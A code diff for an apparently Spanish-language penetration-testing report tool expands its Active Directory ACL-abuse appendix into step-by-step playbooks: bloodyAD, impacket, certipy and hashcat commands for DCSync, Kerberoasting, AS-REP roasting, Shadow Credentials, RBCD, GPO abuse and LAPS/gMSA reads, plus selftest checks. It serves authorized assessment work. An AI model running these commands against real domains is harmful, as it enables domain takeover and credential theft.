@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.15.1"
+__version__ = "2.16.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -6427,42 +6427,108 @@ def _adcs_esc_ref_lines(all_findings):
 # contra la IP, pass-the-hash con '-p :<hash>'. Placeholders: TÚ = tu cuenta; VÍCTIMA/OBJETO/GRUPO =
 # el objeto controlado; IP/DC/DOM = objetivo. Solo se renderiza si el run detectó AD/LDAP.
 _ACL_ABUSE_REF = [
-    ("GenericAll / FullControl",
-     "Control total del objeto. Grupo → te añades; cuenta → le reseteas la contraseña (o Shadow Creds).",
-     "bloodyAD … add groupMember GRUPO TÚ   ·   (cuenta) bloodyAD … set password VÍCTIMA 'Newp@ss1'"),
-    ("GenericWrite / WriteProperty",
-     "Escribe atributos: SPN falso → Kerberoast dirigido, o msDS-KeyCredentialLink → Shadow Credentials.",
-     "bloodyAD … set object VÍCTIMA servicePrincipalName -v HTTP/x ; impacket-GetUserSPNs -request-user VÍCTIMA DOM/TÚ:PASS ; (luego limpia el SPN)"),
-    ("WriteDacl",
-     "Reescribe la DACL del objeto → te concedes GenericAll y abusas como la fila de arriba.",
-     "bloodyAD … add genericAll OBJETO TÚ"),
-    ("WriteOwner",
-     "Te haces dueño del objeto → ya como dueño te das GenericAll → abusas.",
-     "bloodyAD … set owner OBJETO TÚ ; bloodyAD … add genericAll OBJETO TÚ"),
-    ("Self / AddSelf",
-     "Derecho 'Self' sobre el atributo 'member' de un grupo → te añades tú mismo a ese grupo.",
-     "bloodyAD … add groupMember GRUPO TÚ"),
-    ("ForceChangePassword",
-     "Extended right de reset: le pones la contraseña que quieras a la víctima sin saber la actual.",
-     "bloodyAD … set password VÍCTIMA 'Newp@ss1'   ·   net rpc password VÍCTIMA -U DOM/TÚ%PASS -S DC"),
-    ("AllExtendedRights",
-     "Engloba ForceChangePassword (cuenta) y DS-Replication-Get-Changes* (sobre el dominio → DCSync).",
-     "(cuenta) bloodyAD … set password VÍCTIMA 'Newp@ss1'   ·   (dominio) impacket-secretsdump -just-dc DOM/TÚ:PASS@DC"),
-    ("AddKeyCredentialLink (Shadow Creds)",
-     "Escribes msDS-KeyCredentialLink → PKINIT con tu cert → hash NT. Vale en gMSA/equipo/smart-card (donde el reset no sirve).",
-     "certipy shadow auto -u TÚ@DOM -p PASS -account VÍCTIMA -dc-ip IP"),
-    ("ReadGMSAPassword",
-     "Lees msDS-ManagedPassword de una gMSA → su hash NT directamente (no hay que crackear nada).",
-     "nxc ldap IP -u TÚ -p PASS --gmsa   ·   bloodyAD … get object 'GMSA$' --attr msDS-ManagedPassword"),
-    ("ReadLAPSPassword",
-     "Lees ms-Mcs-AdmPwd (LAPS v1) / msLAPS-Password (v2) → contraseña de admin local del equipo.",
-     "nxc ldap IP -u TÚ -p PASS -M laps   ·   bloodyAD … get object 'EQUIPO$' --attr ms-Mcs-AdmPwd"),
-    ("DS-Replication-Get-Changes[-All] (DCSync)",
-     "Derecho de replicación sobre el dominio → vuelcas TODOS los hashes (krbtgt incluido) sin ser DA.",
-     "impacket-secretsdump -just-dc DOM/TÚ:PASS@DC   (…-just-dc-user krbtgt → Golden Ticket)"),
-    ("Owns (propiedad del objeto)",
-     "El dueño puede reescribir la DACL aunque no tenga ACE explícita → te das GenericAll y sigues.",
-     "bloodyAD … add genericAll OBJETO TÚ"),
+    {"edge": "GenericAll / GenericWrite / Self (AddSelf) sobre un GRUPO",
+     "when": "Te añades al grupo. Si es Domain Admins / Enterprise Admins / Administrators → ya eres DA. (FullControl = GenericAll.)",
+     "steps": [
+         "bloodyAD … add groupMember 'Domain Admins' ME   # te metes en el grupo",
+         "nxc smb DC -u ME -p 'PASS'   # verifica: ahora sale (Pwn3d!)",
+         "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # si el grupo da DA → vuelca el NTDS",
+         "bloodyAD … remove groupMember 'Domain Admins' ME   # LIMPIEZA: sal del grupo al acabar",
+     ]},
+    {"edge": "WriteDacl sobre un objeto",
+     "when": "Reescribes la DACL → te concedes GenericAll → abusas con la técnica del objetivo (grupo/cuenta/dominio).",
+     "steps": [
+         "bloodyAD … add genericAll OBJETO ME   # 1) te das control total sobre OBJETO",
+         "bloodyAD … add groupMember OBJETO ME   # 2a) si OBJETO es un grupo → métete",
+         "bloodyAD … set password OBJETO 'Newp@ss1!'   # 2b) si OBJETO es una cuenta → resetea (o Kerberoast/Shadow Creds, abajo)",
+     ]},
+    {"edge": "WriteOwner sobre un objeto",
+     "when": "Te haces dueño → como dueño te concedes GenericAll → abusas. 3 pasos.",
+     "steps": [
+         "bloodyAD … set owner OBJETO ME   # 1) te haces dueño de OBJETO",
+         "bloodyAD … add genericAll OBJETO ME   # 2) ya como dueño, te das GenericAll",
+         "bloodyAD … add groupMember OBJETO ME   # 3) (grupo) ; o set password OBJETO 'Newp@ss1!' (cuenta)",
+     ]},
+    {"edge": "Owns (ya eres dueño del objeto)",
+     "when": "El dueño puede reescribir la DACL aunque no tenga ACE explícita.",
+     "steps": [
+         "bloodyAD … add genericAll OBJETO ME   # te das GenericAll y sigues con grupo/cuenta como arriba",
+     ]},
+    {"edge": "ForceChangePassword sobre una CUENTA",
+     "when": "Reset de contraseña sin saber la actual. RUIDOSO: rompe el login del dueño — úsalo si no te importa, o si no hay SPN/ADCS para las vías sigilosas.",
+     "steps": [
+         "bloodyAD … set password VICTIMA 'Newp@ss1!'   # le pones la contraseña que quieras",
+         "nxc smb DC -u VICTIMA -p 'Newp@ss1!'   # entra como VICTIMA (o evil-winrm/psexec)",
+         "net rpc password VICTIMA 'Newp@ss1!' -U DOM/ME%'PASS' -S DC   # alternativa sin bloodyAD/impacket",
+     ]},
+    {"edge": "GenericWrite / GenericAll sobre una CUENTA → Kerberoast dirigido",
+     "when": "Le plantas un SPN, pides su TGS y lo crackeas offline. NO cambia su contraseña (sigiloso).",
+     "steps": [
+         "bloodyAD … set object VICTIMA servicePrincipalName -v 'HTTP/kerb.DOM'   # 1) planta un SPN",
+         "impacket-GetUserSPNs -request-user VICTIMA -dc-ip DC DOM/ME:'PASS' -outputfile tgs.hash   # 2) pide el TGS",
+         "hashcat -m 13100 tgs.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline",
+         "bloodyAD … set object VICTIMA servicePrincipalName   # 4) LIMPIEZA: borra el SPN (sin -v lo quita)",
+     ]},
+    {"edge": "GenericWrite / GenericAll sobre una CUENTA → AS-REP roast dirigido",
+     "when": "Le quitas la pre-autenticación Kerberos, pides su AS-REP y lo crackeas. Alternativa si no quieres plantar un SPN.",
+     "steps": [
+         "bloodyAD … add uac VICTIMA -f DONT_REQ_PREAUTH   # 1) desactiva la pre-auth de VICTIMA",
+         "impacket-GetNPUsers DOM/VICTIMA -no-pass -request -dc-ip DC -format hashcat -outputfile asrep.hash   # 2) pide el AS-REP",
+         "hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline",
+         "bloodyAD … remove uac VICTIMA -f DONT_REQ_PREAUTH   # 4) LIMPIEZA: restaura la pre-auth",
+     ]},
+    {"edge": "GenericWrite / GenericAll / AddKeyCredentialLink → Shadow Credentials",
+     "when": "Escribes msDS-KeyCredentialLink → te autenticas por certificado (PKINIT) → sacas su hash NT. El ÚNICO camino cuando la cuenta es gMSA / de equipo / exige smart-card (ahí el reset no sirve). Requiere AD CS/PKINIT en el dominio.",
+     "steps": [
+         "certipy shadow auto -u ME@DOM -p 'PASS' -account VICTIMA -dc-ip DC   # añade el cert y saca el hash NT (+ un TGT)",
+         "evil-winrm -i DC -u VICTIMA -H <NThash>   # usa el hash (pass-the-hash) ; o getTGT.py con el .ccache",
+     ]},
+    {"edge": "GenericAll / GenericWrite sobre un EQUIPO → RBCD",
+     "when": "Resource-Based Constrained Delegation: delegas hacia el equipo desde una cuenta que controlas y te haces pasar por Administrator EN ese equipo (SYSTEM).",
+     "steps": [
+         "impacket-addcomputer -computer-name 'ATK$' -computer-pass 'Str0ngP@ss1' -dc-ip DC DOM/ME:'PASS'   # 1) crea una cuenta de equipo (si MachineAccountQuota>0; si no, usa una que ya controles)",
+         "impacket-rbcd -delegate-from 'ATK$' -delegate-to 'TARGET$' -action write -dc-ip DC DOM/ME:'PASS'   # 2) configura RBCD (o: bloodyAD … add rbcd TARGET$ ATK$)",
+         "impacket-getST -spn cifs/TARGET.DOM -impersonate Administrator -dc-ip DC DOM/'ATK$':'Str0ngP@ss1'   # 3) S4U → ticket de Administrator",
+         "KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass TARGET.DOM   # 4) SYSTEM en el equipo",
+     ]},
+    {"edge": "GenericAll / WriteProperty sobre un GPO → abuso de GPO",
+     "when": "Modificas un GPO que controlas → tarea programada / admin local en TODOS los equipos y usuarios donde aplica ese GPO.",
+     "steps": [
+         "pygpoabuse DOM/ME:'PASS' -gpo-id GPO-GUID -command 'net localgroup administrators ME /add' -dc-ip DC   # inyecta la acción en el GPO",
+         "# espera al gpupdate del objetivo (~90 min) o fuérzalo si tienes sesión ; en Windows: SharpGPOAbuse",
+     ]},
+    {"edge": "DS-Replication-Get-Changes[-All] (DCSync) sobre el DOMINIO",
+     "when": "Derecho de replicación sobre el dominio → vuelcas TODOS los hashes (krbtgt incluido) sin ser DA.",
+     "steps": [
+         "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # vuelca el NTDS entero",
+         "impacket-secretsdump -just-dc-user krbtgt DOM/ME:'PASS'@DC   # solo krbtgt → Golden Ticket",
+     ]},
+    {"edge": "GenericAll / WriteDacl / WriteOwner sobre el DOMINIO → te concedes DCSync",
+     "when": "Control sobre el objeto dominio: date tú mismo el derecho de replicación y haz DCSync.",
+     "steps": [
+         "bloodyAD … add dcsync ME   # te concedes DS-Replication-Get-Changes[-All]",
+         "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # ahora DCSync",
+     ]},
+    {"edge": "ReadGMSAPassword sobre una gMSA",
+     "when": "Lees el managed password (msDS-ManagedPassword) de una gMSA → su hash NT directamente (no hay que crackear nada).",
+     "steps": [
+         "nxc ldap DC -u ME -p 'PASS' --gmsa   # lee el hash NT de las gMSA legibles",
+         "bloodyAD … get object 'GMSA$' --attr msDS-ManagedPassword   # alternativa",
+         "evil-winrm -i DC -u 'GMSA$' -H <NThash>   # úsalo (pass-the-hash)",
+     ]},
+    {"edge": "ReadLAPSPassword sobre un EQUIPO",
+     "when": "Lees ms-Mcs-AdmPwd (LAPS v1) / msLAPS-Password (v2) → contraseña del admin local de ese equipo.",
+     "steps": [
+         "nxc ldap DC -u ME -p 'PASS' -M laps   # lee las contraseñas LAPS legibles",
+         "bloodyAD … get object 'HOST$' --attr ms-Mcs-AdmPwd   # alternativa (v1) ; --attr msLAPS-Password (v2)",
+         "nxc smb HOST -u administrator -p 'LAPS-pass' --local-auth   # entra como admin local",
+     ]},
+    {"edge": "AllExtendedRights",
+     "when": "'Comodín' que engloba varios derechos con GUID: ForceChangePassword (cuenta), DS-Replication-Get-Changes* (dominio → DCSync) y ReadLAPS. Aplica la técnica del objetivo.",
+     "steps": [
+         "bloodyAD … set password VICTIMA 'Newp@ss1!'   # (cuenta) equivale a ForceChangePassword",
+         "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # (dominio) equivale a DCSync",
+     ]},
 ]
 _ACL_ABUSE_PRESENT_RE = re.compile(
     r"\bLDAP\b|\bKerberos\b|Domain Admins|Enterprise Admins|\bDCSync\b|BloodHound|daclread|"
@@ -16845,18 +16911,25 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
         adcs_html = ""
     _acl_ref = _acl_abuse_ref_lines(all_findings)
     if _acl_ref:
-        _rows_acl = "".join(
-            f'<tr><td><code>{_h(_e)}</code></td><td>{_h(_w)}</td><td><code>{_h(_cmd)}</code></td></tr>'
-            for _e, _w, _cmd in _acl_ref)
-        aclref_html = ('<details id="sec-aclref"><summary>Apéndice · Abuso de ACL/DACL — referencia '
+        _acl_blocks = []
+        for _ab in _acl_ref:
+            _steps_html = []
+            for _st in _ab["steps"]:
+                _cmd_part = _st.split("   #", 1)[0].rstrip()   # el comando real (sin el comentario inline)
+                _btn = _copy_btn(_cmd_part) if (_cmd_part and not _cmd_part.startswith("#")) else ""
+                _steps_html.append(f'<li><code>{_h(_st)}</code>{_btn}</li>')
+            _acl_blocks.append(
+                f'<h4 class="subhead">{_h(_ab["edge"])}</h4>'
+                f'<p class="miss">{_h(_ab["when"])}</p>'
+                f'<ol class="next">{"".join(_steps_html)}</ol>')
+        aclref_html = ('<details id="sec-aclref"><summary>Apéndice · Abuso de ACL/DACL — paso a paso '
                        f'<span class="pill">{len(_acl_ref)}</span></summary><div class="body">'
                        '<p class="miss">Para cada derecho que BloodHound / <code>nxc -M daclread</code> marque sobre un '
-                       'objeto de alto valor, el comando concreto para abusarlo. Prefijo común: '
+                       'objeto de alto valor, el paso a paso completo para abusarlo (abuso · uso · limpieza). Prefijo común: '
                        '<code>bloodyAD --host &lt;DC&gt; -d &lt;DOM&gt; -u &lt;TÚ&gt; -p &lt;PASS&gt;</code> '
-                       '(pass-the-hash: <code>-p :&lt;NThash&gt;</code>). Referencia para el operador, no un hallazgo: '
-                       'solo aparece porque este run detectó AD/LDAP.</p>'
-                       '<table><tr><th>Derecho (edge)</th><th>Qué es / cuándo</th><th>Comando de abuso</th></tr>'
-                       f'{_rows_acl}</table></div></details>')
+                       '(pass-the-hash: <code>-p :&lt;NThash&gt;</code>; sustituye ME / VICTIMA / OBJETO / TARGET$ / DOM / DC). '
+                       'Referencia para el operador, no un hallazgo: solo aparece porque este run detectó AD/LDAP.</p>'
+                       f'{"".join(_acl_blocks)}</div></details>')
     else:
         aclref_html = ""
 
@@ -17087,15 +17160,16 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
 
     _acl_ref = _acl_abuse_ref_lines(all_findings)
     if _acl_ref:
-        L += ["## Apéndice · Abuso de ACL/DACL — referencia", "",
+        L += ["## Apéndice · Abuso de ACL/DACL — paso a paso", "",
               "_Para cada derecho que BloodHound / `nxc -M daclread` marque sobre un objeto de alto valor, el "
-              "comando concreto para abusarlo. Prefijo común: `bloodyAD --host <DC> -d <DOM> -u <TÚ> -p <PASS>` "
-              "(pass-the-hash: `-p :<NThash>`). Referencia para el operador, no un hallazgo: solo aparece porque "
-              "este run detectó AD/LDAP._", "",
-              "| Derecho (edge) | Qué es / cuándo | Comando de abuso |", "|---|---|---|"]
-        for _e, _w, _cmd in _acl_ref:
-            L.append(f"| `{_e}` | {_md_esc(_w)} | `{_cmd}` |")
-        L.append("")
+              "paso a paso completo para abusarlo (abuso · uso · limpieza). Prefijo común: "
+              "`bloodyAD --host <DC> -d <DOM> -u <TÚ> -p <PASS>` (pass-the-hash: `-p :<NThash>`; sustituye "
+              "ME / VICTIMA / OBJETO / TARGET$ / DOM / DC). Referencia para el operador, no un hallazgo: solo "
+              "aparece porque este run detectó AD/LDAP._", ""]
+        for _ab in _acl_ref:
+            L += [f"### {_ab['edge']}", "", f"_{_ab['when']}_", ""]
+            L += [f"{_i}. `{_st}`" for _i, _st in enumerate(_ab["steps"], 1)]
+            L.append("")
 
     L += ["## Apéndice · Metodología de severidad", ""]
     L += [f"- {_md_esc(_ln)}" for _ln in _SEVERITY_METHOD_LINES]
@@ -25277,9 +25351,17 @@ def selftest():
     # Complementa la auditoría dinámica (_surface_acl_abuse): referencia estática de TODOS los edges.
     assert _acl_abuse_ref_lines([("info", "puerto 80 abierto, nada de directorio")]) == []
     _aclr = _acl_abuse_ref_lines([("critica", "AD (cred svc): GenericAll sobre 'Domain Admins'")])
-    assert len(_aclr) == len(_ACL_ABUSE_REF) and all(len(_row) == 3 for _row in _aclr)   # (edge, qué es, comando)
-    assert any("DCSync" in _e for _e, _w, _c in _aclr) and any("Shadow Creds" in _e for _e, _w, _c in _aclr)
-    assert any("bloodyAD" in _c for _e, _w, _c in _aclr)   # los comandos de abuso son concretos
+    assert len(_aclr) == len(_ACL_ABUSE_REF)
+    assert all(isinstance(_b, dict) and {"edge", "when", "steps"} <= set(_b) and _b["steps"] for _b in _aclr)
+    _acl_edges = " · ".join(_b["edge"] for _b in _aclr)
+    _acl_steps = " ".join(_s for _b in _aclr for _s in _b["steps"])
+    for _tech in ("DCSync", "Shadow Cred", "Kerberoast", "AS-REP", "RBCD", "GPO",
+                  "ReadGMSAPassword", "ReadLAPSPassword", "WriteOwner", "WriteDacl", "ForceChangePassword"):
+        assert _tech in _acl_edges, _tech   # cada técnica tiene su propio bloque paso a paso
+    for _tool in ("bloodyAD", "impacket-secretsdump", "impacket-GetUserSPNs", "impacket-GetNPUsers",
+                  "impacket-getST", "certipy shadow", "hashcat -m 13100", "hashcat -m 18200", "pygpoabuse"):
+        assert _tool in _acl_steps, _tool   # los comandos concretos de cada paso están presentes
+    assert "LIMPIEZA" in _acl_steps   # el paso a paso incluye limpieza / rollback explícito
     _real_all3 = globals()["_all_findings"]
     try:
         globals()["_all_findings"] = lambda *a, **k: [("critica", "LDAP (cred u): DCSync permitido")]
@@ -25289,8 +25371,10 @@ def selftest():
         _md_noacl = build_markdown("10.0.0.9", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
     finally:
         globals()["_all_findings"] = _real_all3
-    assert "Abuso de ACL/DACL — referencia" in _md_acl and "ReadGMSAPassword" in _md_acl
+    assert "Abuso de ACL/DACL — paso a paso" in _md_acl and "ReadGMSAPassword" in _md_acl
+    assert "### " in _md_acl and "impacket-getST" in _md_acl   # render por bloques (no tabla)
     assert "sec-aclref" in _html_acl and "bloodyAD" in _html_acl
+    assert '<ol class="next">' in _html_acl and "paso a paso" in _html_acl   # pasos numerados por bloque
     assert "Abuso de ACL/DACL" not in _md_noacl   # sin AD/LDAP: el apéndice NO aparece
 
     # Nota de revisión manual + vulners NSE en la metodología (Reconnoitre: el recon es el principio).
